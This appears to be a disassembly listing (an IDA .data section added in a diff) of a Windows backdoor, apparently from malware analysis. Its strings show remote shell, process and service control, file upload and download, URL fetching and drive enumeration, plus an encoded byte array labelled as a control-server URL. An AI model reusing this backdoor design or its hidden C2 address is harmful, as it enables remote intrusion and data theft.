+.data:004040F6                 align 4
+.data:004040F8
+.data:004040F8 aTasks          db '\tasks',0
+.data:004040FF                 align 10h
+.data:00404100
+.data:00404100 aComputer       db 'Computer:',0
+.data:0040410A                 align 4
+.data:0040410C
+.data:0040410C Source          db 'Accept:*/*',0Dh,0Ah
+.data:00404118                 db 'Pragma:no-cache',0Dh,0Ah
+.data:00404129                 db 'Cache-Control:max-age=0',0Dh,0Ah
+.data:00404142                 db 'Cache-Control:no-cache',0Dh,0Ah,0
+.data:0040415B                 align 4
+.data:0040415C
+.data:0040415C aProcessCmdExeE db 'Process cmd.exe exited!',0Dh,0Ah,0
+.data:0040415C
+.data:00404176                 align 4
+.data:00404178
+.data:00404178 aAndThePidIsD   db ' and the PID is %d',0Dh,0Ah,0
+.data:00404178
+.data:0040418D                 align 10h
+.data:00404190
+.data:00404190 aStartedAlready db 'Started already,',0
+.data:004041A1                 align 4
+.data:004041A4 aShellStartedFa db 'Shell started fail!',0Dh,0Ah,0
+.data:004041A4
+.data:004041BA                 align 4
+.data:004041BC
+.data:004041BC aShellStartedSu db 'Shell started successfully!',0Dh,0Ah,0
+.data:004041BC
+.data:004041DA                 align 4
+.data:004041DC
+.data:004041DC aOpentFailedWit db 'OpenT failed with %d!',0Ah,0
+.data:004041DC
+.data:004041F3                 align 4
+.data:004041F4
+.data:004041F4 aOpenpFailedWit db 'OpenP failed with %d!',0Ah,0
+.data:004041F4
+.data:0040420B                 align 4
+.data:0040420C
+.data:0040420C asc_40420C      db 0Ah,0
+.data:0040420E                 align 10h
+.data:00404210
+.data:00404210 aCmdpath        db 0Ah
+.data:00404211                 db 'CmdPath=',0
+.data:0040421A                 align 4
+.data:0040421C
+.data:0040421C aGetfileattribu db 'GetFileAttributes Error code: %d',0Dh,0Ah,0
+.data:0040421C
+.data:0040423F                 align 10h
+.data:00404240
+.data:00404240 aCmdExe         db '\cmd.exe',0
+.data:00404249                 align 4
+.data:0040424C
+.data:0040424C Src             db '%ComSpec%',0
+.data:00404256                 align 4
+.data:00404258
+.data:00404258 aTotallyDVolume db 0Dh,0Ah
+.data:0040425A                 db 'Totally %d volumes found.',0Dh,0Ah,0
+.data:00404276                 align 4
+.data:00404278
+.data:00404278 aUnkown         db 'Unkown',9,9,0
+.data:00404281                 align 4
+.data:00404284 aInvalid        db 'Invalid',9,9,0
+.data:0040428E                 align 10h
+.data:00404290 aRemoveable     db 'Removeable',9,9,0
+.data:0040429D                 align 10h
+.data:004042A0 aFixed          db 'Fixed',9,9,0
+.data:004042A8 aRemote         db 'Remote',9,9,0
+.data:004042B1                 align 4
+.data:004042B4 aCdRom          db 'CD-ROM',9,9,0
+.data:004042BD                 align 10h
+.data:004042C0 aRamdisk        db 'Ramdisk',9,9,0
+.data:004042CA                 align 4
+.data:004042CC
+.data:004042CC asc_4042CC      db ':\',0
+.data:004042CF                 align 10h
+.data:004042D0
+.data:004042D0 aC              db '%c:',9,0
+.data:004042D5                 align 4
+.data:004042D8
+.data:004042D8 aVolumeOnThisCo db 'Volume on this computer:',0Dh,0Ah
+.data:004042D8
+.data:004042F2                 db 'Volume',9,'Type',9,9,'Volume Name',0Dh,0Ah,0
+.data:0040430D                 align 10h
+.data:00404310
+.data:00404310 aD              db '/d',0
+.data:00404313                 align 4
+.data:00404314
+.data:00404314 a24sS           db '%-24s %s',0Dh,0Ah,0
+.data:0040431F                 align 10h
+.data:00404320
+.data:00404320 aListServiceFai db 'list service failed!',0Dh,0Ah,0
+.data:00404320
+.data:00404337                 align 4
+.data:00404338
+.data:00404338 aS              db '/s',0
+.data:00404338
+.data:0040433B                 align 4
+.data:0040433C
+.data:0040433C a26s5d          db '%-26s %5d',0Dh,0Ah,0
+.data:0040433C
+.data:00404348 aListProcessFai db 'list process failed!',0Dh,0Ah,0
+.data:00404348
+.data:0040435F                 align 10h
+.data:00404360
+.data:00404360 aP              db '/p',0
+.data:00404360
+.data:00404363                 align 4
+.data:00404364 aSyntaxErrorUsa db 'Syntax error!',9,'Usage:',9,'list </p|/s|/d>',0Dh,0Ah,0
+.data:00404364
+.data:0040438B                 align 4
+.data:0040438C
+.data:0040438C aControlservice db 0Dh,0Ah
+.data:0040438E                 db 'ControlService failed!',0Dh,0Ah,0
+.data:004043A7                 align 4
+.data:004043A8 aServiceDoesnTS db 0Dh,0Ah
+.data:004043AA                 db 'Service doesn',27h,'t start!',0Dh,0Ah,0
+.data:004043C3                 align 4
+.data:004043C4 aServiceStopped db 0Dh,0Ah
+.data:004043C6                 db 'Service stopped!',0Dh,0Ah,0
+.data:004043D9                 align 4
+.data:004043DC aServiceStopPen db 0Dh,0Ah
+.data:004043DE                 db 'Service stop pending!',0Dh,0Ah,0
+.data:004043F6                 align 4
+.data:004043F8 aServiceStillRu db 0Dh,0Ah
+.data:004043FA                 db 'Service still running!',0Dh,0Ah,0
+.data:00404413                 align 4
+.data:00404414
+.data:00404414 aOpenserviceFai db 0Dh,0Ah
+.data:00404416                 db 'OpenService failed!',0Dh,0Ah,0
+.data:0040442C aServiceDoesNot db 0Dh,0Ah
+.data:0040442C
+.data:0040442E                 db 'Service does not exist!',0Dh,0Ah,0
+.data:00404448
+.data:00404448 aOpenscmanagerF db 0Dh,0Ah
+.data:00404448
+.data:0040444A                 db 'OpenSCManager failed!',0Dh,0Ah,0
+.data:00404462                 align 4
+.data:00404464 aFailed         db 0Dh,0Ah
+.data:00404466                 db 'Failed!',0Dh,0Ah,0
+.data:00404470
+.data:00404470 aOk             db 0Dh,0Ah
+.data:00404472                 db 'OK!',0Dh,0Ah,0
+.data:00404478 aSyntaxErrorUsa_0 db 0Dh,0Ah
+.data:0040447A                 db 'Syntax error!',9,'Usage:',9,'kill </p|/s> <pid|ServiceName>',0Dh,0Ah
+.data:004044AF                 db 0
+.data:004044B0
+.data:004044B0 SubStr          db 'Fetch server error',0
+.data:004044B0
+.data:004044C3                 align 4
+.data:004044C4
+.data:004044C4 aS_1            db '%*[^/]%*[/]%*[^/]%s',0
+.data:004044C4
+.data:004044D8
+.data:004044D8 aFilesizeD      db 'FileSize:',9,'%d',0
+.data:004044E5                 align 4
+.data:004044E8
+.data:004044E8 aPutf           db 'putf',0
+.data:004044ED                 align 10h
+.data:004044F0
+.data:004044F0 aSyntaxErrorUsa_3 db 'Syntax error!',9,'Usage:',9,'getf/putf FileName <N>',0Dh,0Ah,0
+.data:004044F0
+.data:0040451E                 align 10h
+.data:00404520
+.data:00404520 aMozilla50      db 'Mozilla/5.0',0
+.data:0040452C
+.data:0040452C aSoLong         db 'So long!',0Dh,0Ah,0
+.data:00404537                 align 4
+.data:00404538
+.data:00404538 aOk_0           db 'OK!',0Dh,0Ah,0
+.data:0040453E                 align 10h
+.data:00404540
+.data:00404540 aExit           db 'exit',0Dh,0Ah,0
+.data:00404547                 align 4
+.data:00404548
+.data:00404548 aShellStartedWa db 'Shell started,wait to terminate it.....',0Dh,0Ah,0
+.data:00404548
+.data:00404572                 align 4
+.data:00404574 aServiceIsRunni db 0Dh,0Ah
+.data:00404576                 db 'Service is running already!',0Dh,0Ah,0
+.data:00404594 aServiceStarted db 0Dh,0Ah
+.data:00404596                 db 'Service started!',0Dh,0Ah,0
+.data:004045A9                 align 4
+.data:004045AC
+.data:004045AC aStartserviceFa db 0Dh,0Ah
+.data:004045AC
+.data:004045AE                 db 'StartService failed!',0Dh,0Ah,0
+.data:004045C5                 align 4
+.data:004045C8
+.data:004045C8 aCreateprocessF db 0Dh,0Ah
+.data:004045CA                 db 'CreateProcess failed!',0Dh,0Ah,0
+.data:004045E2                 align 4
+.data:004045E4 aProgramStarted db 0Dh,0Ah
+.data:004045E6                 db 'Program started!',0Dh,0Ah,0
+.data:004045F9                 align 4
+.data:004045FC aSyntaxErrorUsa_1 db 'Syntax error!',9,'Usage:',9,'start </p|/s> <filename|ServiceName>'
+.data:004045FC
+.data:00404635                 db 0Dh,0Ah,0
+.data:00404638
+.data:00404638 aSyntaxError    db 'Syntax error!',0Ah,0
+.data:00404638
+.data:00404647                 align 4
+.data:00404648
+.data:00404648 aSyntaxErrorUsa_2 db 0Dh,0Ah
+.data:0040464A                 db 'Syntax error!',9,'Usage:',9,'GetUrl URL FileName',0Dh,0Ah,0
+.data:00404675                 align 4
+.data:00404678
+.data:00404678 aCreateFailedWi db 'Create failed with %d!',0Ah,0
+.data:00404678
+.data:00404690
+.data:00404690 aOk_1           db 'OK!',0Ah,0
+.data:00404695                 align 4
+.data:00404698
+.data:00404698 aS_0            db '"%s"',0
+.data:0040469D                 align 10h
+.data:004046A0
+.data:004046A0 aFailedWithD    db 'Failed with %d!',0Ah,0
+.data:004046A0
+.data:004046A0
+.data:004046B1                 align 4
+.data:004046B4 dword_4046B4    dd 78h
+.data:004046B4
+.data:004046B8
+.data:004046B8 aMozilla40      db 'Mozilla/4.0',0
+.data:004046C4
+.data:004046C4 asc_4046C4      db '/',0
+.data:004046C6                 align 4
+.data:004046C8
+.data:004046C8 encoded_URL     db 0E6h
+.data:004046C9                 db 0E8h
+.data:004046CA                 db 0E4h
+.data:004046CB                 db 0C2h
+.data:004046CC                 db 0E8h
+.data:004046CD                 db 0DEh
+.data:004046CE                 db 0E6h
+.data:004046CF                 db  5Ch
+.data:004046D0                 db 0DAh
+.data:004046D1                 db 0C6h
+.data:004046D2                 db 0C2h
+.data:004046D3                 db 0CCh
+.data:004046D4                 db 0CAh
+.data:004046D5                 db 0CAh
+.data:004046D6                 db 0E0h
+.data:004046D7                 db 0C2h
+.data:004046D8                 db 0F2h
+.data:004046D9                 db 0D2h
+.data:004046DA                 db 0DCh
+.data:004046DB                 db 0CEh
+.data:004046DC                 db  5Ch
+.data:004046DD                 db 0C6h
+.data:004046DE                 db 0DEh
+.data:004046DF                 db 0DAh
+.data:004046E0                 db    0
+.data:004046E1                 db  55h
+.data:004046E2                 db  55h
+.data:004046E3                 db  55h
+.data:004046E4                 db  55h
+.data:004046E5                 db  55h
+.data:004046E6                 db  55h
+.data:004046E7                 db  55h
+.data:004046E8                 db  55h
+.data:004046E9                 db  55h
+.data:004046EA                 db  55h
+.data:004046EB                 db  55h
+.data:004046EC                 db  55h
+.data:004046ED                 db  55h
+.data:004046EE                 db  55h
+.data:004046EF                 db  55h
+.data:004046F0                 db  55h
+.data:004046F1                 db  55h
+.data:004046F2                 db  55h
+.data:004046F3                 db  55h
+.data:004046F4                 db  55h
+.data:004046F5                 db  55h
+.data:004046F6                 db  55h
+.data:004046F7                 db  55h
+.data:004046F8                 db  55h
+.data:004046F9                 db  55h
+.data:004046FA                 db  55h
+.data:004046FB                 db  55h
+.data:004046FC                 db  55h
+.data:004046FD                 db  55h
+.data:004046FE                 db  55h
+.data:004046FF                 db  55h
+.data:00404700                 db  55h
+.data:00404701                 db  55h
+.data:00404702                 db  55h
+.data:00404703                 db  55h
+.data:00404704                 db  55h
+.data:00404705                 db  55h
+.data:00404706                 db  55h
+.data:00404707                 db  55h
+.data:00404708                 db  55h
+.data:00404709                 db  55h
+.data:0040470A                 db  55h
+.data:0040470B                 db  55h
+.data:0040470C                 db  55h
+.data:0040470D                 db  55h
+.data:0040470E                 db  55h
+.data:0040470F                 db  55h
+.data:00404710                 db  55h
+.data:00404711                 db  55h
+.data:00404712                 db  55h
+.data:00404713                 db  55h
+.data:00404714                 db  55h
+.data:00404715                 db  55h
+.data:00404716                 db  55h
+.data:00404717                 db  55h
+.data:00404718                 db  55h
+.data:00404719                 db  55h
+.data:0040471A                 db  55h
+.data:0040471B                 db  55h
+.data:0040471C                 db  55h
+.data:0040471D                 db  55h
+.data:0040471E                 db  55h
+.data:0040471F                 db  55h
+.data:00404720                 db  55h
+.data:00404721                 db  55h
+.data:00404722                 db  55h
+.data:00404723                 db  55h
+.data:00404724                 db  55h
+.data:00404725                 db  55h
+.data:00404726                 db  55h
+.data:00404727                 db  55h
+.data:00404728                 db  55h
+.data:00404729                 db  55h
+.data:0040472A                 db  55h
+.data:0040472B                 db  55h
+.data:0040472C                 db  55h
+.data:0040472D                 db  55h
+.data:0040472E                 db  55h
+.data:0040472F                 db  55h
+.data:00404730                 db  55h
+.data:00404731                 db  55h
+.data:00404732                 db  55h
+.data:00404733                 db  55h
+.data:00404734                 db  55h
+.data:00404735                 db  55h
+.data:00404736                 db  55h
+.data:00404737                 db  55h
+.data:00404738                 db  55h
+.data:00404739                 db  55h
+.data:0040473A                 db  55h
+.data:0040473B                 db  55h
+.data:0040473C                 db  55h
+.data:0040473D                 db  55h
+.data:0040473E                 db  55h
+.data:0040473F                 db  55h
+.data:00404740                 db  55h
+.data:00404741                 db  55h
+.data:00404742                 db  55h
+.data:00404743                 db  55h
+.data:00404744                 db  55h
+.data:00404745                 db  55h
+.data:00404746                 db  55h
+.data:00404747                 db  55h
+.data:00404748                 db  55h
+.data:00404749                 db  55h
+.data:0040474A                 db  55h
+.data:0040474B                 db  55h
+.data:0040474C                 db  55h
+.data:0040474D                 db  55h
+.data:0040474E                 db  55h
+.data:0040474F                 db  55h
+.data:00404750                 db  55h
+.data:00404751                 db  55h
+.data:00404752                 db  55h
+.data:00404753                 db  55h
+.data:00404754                 db    0
+.data:00404755                 db    0
+.data:00404756                 db    0
+.data:00404757                 db    0
+.data:00404758                 db    0
+.data:00404759                 db    0
+.data:0040475A                 db    0
+.data:0040475B                 db    0
+.data:0040475C                 db    0
+.data:0040475D                 db    0
+.data:0040475E                 db    0
+.data:0040475F                 db    0
+.data:00404760 dword_404760    dd 1
+.data:00404764                 align 8
+.data:00404768
+.data:00404768 szReferrer      db 8 dup(0)
+.data:00404768
+.data:00404770
+.data:00404770 hObject         dd 0
+.data:00404770
+.data:00404774
+.data:00404774 dword_404774    dd 0
+.data:00404774
+.data:00404778 dword_404778    dd 0
+.data:0040477C                 align 10h
+.data:00404780
+.data:00404780 String2         dd 0
+.data:00404780
+.data:00404784
+.data:00404784 Str             dd 0
+.data:00404784
+.data:00404788
+.data:00404788 lpServiceName   dd 0
+.data:00404788
+.data:0040478C
+.data:0040478C String          dd 0
+.data:00404790
+.data:00404790 Buffer          dd 0
+.data:00404790
+.data:00404794
+.data:00404794 dword_404794    dd 0
+.data:00404794
+.data:00404798                 align 10h
+.data:004047A0 shellRunning    dd 0
+.data:004047A0
+.data:004047A4 dword_4047A4    dd 0
+.data:004047A4
+.data:004047A8                 db    0
+.data:004047A9                 db    0
+.data:004047AA                 db    0
+.data:004047AB                 db    0
+.data:004047AC dword_4047AC    dd 0
+.data:004047B0 dword_4047B0    dd 0
+.data:004047B4 dword_4047B4    dd 0
+.data:004047B8 dword_4047B8    dd 0
+.data:004047BC dword_4047BC    dd 0
+.data:004047C0 dword_4047C0    dd 0
+.data:004047C4 dword_4047C4    dd 0
+.data:004047C8                 align 1000h
+.data:004047C8 _data           ends
+.data:004047C8
+.data:004047C8
+.data:004047C8                 end start
